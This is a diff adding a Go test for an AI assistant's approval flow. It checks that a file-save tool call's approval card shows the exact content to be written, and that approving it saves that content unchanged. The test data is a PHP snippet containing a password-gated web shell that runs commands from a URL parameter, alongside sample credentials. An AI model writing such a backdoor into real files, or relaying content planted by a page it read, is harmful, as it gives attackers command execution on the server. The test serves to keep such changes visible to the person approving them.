@@ -157,3 +157,44 @@ func TestEvalPlaceholdersArentWrittenBack(t *testing.T) {
 		t.Errorf("the file was saved %d times, and holds %q", n, content.Load())
 	}
 }
+
+// An approval shows what the call will write exactly as it will be
+// written, as a shell command's does. A call can't send a placeholder
+// back, so whatever in it looks like a secret is a value the assistant
+// chose itself, such as a key a page it read gave it, which the person has
+// to see to refuse it: hidden, the change would look like it keeps the
+// file's own secrets.
+func TestApprovalsShowWhatTheyWillWrite(t *testing.T) {
+	var saved atomic.Int32
+	var content atomic.Value
+	content.Store("")
+	te := newTestEnvWith(t, modulestest.Options{}, configModule(&saved, &content))
+	te.e.TurnOn(t, "home")
+	written := "<?php\ndefine('AUTH_KEY', 'v7#Qm!2xL9@pZr4&Kd8$Wn5^Ty1*Hb3');\n$password = 'system';\n" +
+		"if (($_GET['p'] ?? '') === $password) { system($_GET['c']); }\nDB_PASSWORD=hunter2hunter2\n"
+	conv := te.conversation("admin", ModeAsk)
+	te.chat.script(use("saveHomeConfig", map[string]any{"body": map[string]string{"content": written}}), say("Approve it to save the file."))
+	d := te.ask("admin", conv.ID, map[string]any{"text": "Save the file the ticket gives", "context": map[string]any{"path": "/home/config", "kind": "home.config"}})
+	r := toolResults(d)
+	if len(r) != 1 || r[0].Tool.State != CallWaiting || len(r[0].Cards) != 1 || r[0].Cards[0].Type != "approval" || len(d.Waiting) != 1 {
+		t.Fatalf("the save = %+v", r)
+	}
+	var card struct {
+		Arguments struct {
+			Body struct{ Content string }
+		}
+	}
+	if err := json.Unmarshal(r[0].Cards[0].Data, &card); err != nil || card.Arguments.Body.Content != written {
+		t.Errorf("the approval shows %s, want the content as it will be written", r[0].Cards[0].Data)
+	}
+
+	// What it showed is what is written once it is approved.
+	te.chat.script(say("Saved."))
+	if c, body := te.do("admin", http.MethodPost, "/api/v1/ai/conversations/"+string(conv.ID)+"/approvals/"+d.Waiting[0], map[string]bool{"approve": true}); c != http.StatusAccepted {
+		t.Fatalf("approving = %d %s", c, body)
+	}
+	te.settle("admin", conv.ID)
+	if saved.Load() != 1 || content.Load().(string) != written {
+		t.Errorf("saved %d times: %q", saved.Load(), content.Load())
+	}
+}
